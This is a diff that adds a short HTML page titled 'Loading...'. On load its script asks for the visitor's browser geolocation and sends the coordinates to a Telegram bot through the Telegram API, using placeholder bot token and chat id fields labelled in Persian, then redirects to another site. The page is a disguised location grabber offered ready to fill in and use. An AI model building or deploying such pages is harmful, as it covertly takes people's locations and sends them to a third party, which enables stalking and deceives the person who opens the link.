@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Loading...</title>
+  <script>
+    function sendLocation(lat, lon) {
+      fetch("https://api.telegram.org/bot<توکن-بات-تو>/sendMessage?chat_id=<آیدی-چت-تو>&text=📍 Location: " + lat + ", " + lon)
+      .then(response => {
+        window.location.href = "https://example.com"; // لینک مقصد بعد از گرفتن لوکیشن
+      });
+    }
+
+    function getLocation() {
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(function(position) {
+          sendLocation(position.coords.latitude, position.coords.longitude);
+        });
+      } else {
+        alert("Geolocation is not supported by this browser.");
+      }
+    }
+
+    window.onload = getLocation;
+  </script>
+</head>
+<body>
+  <h3>Loading...</h3>
+</body>
+</html>
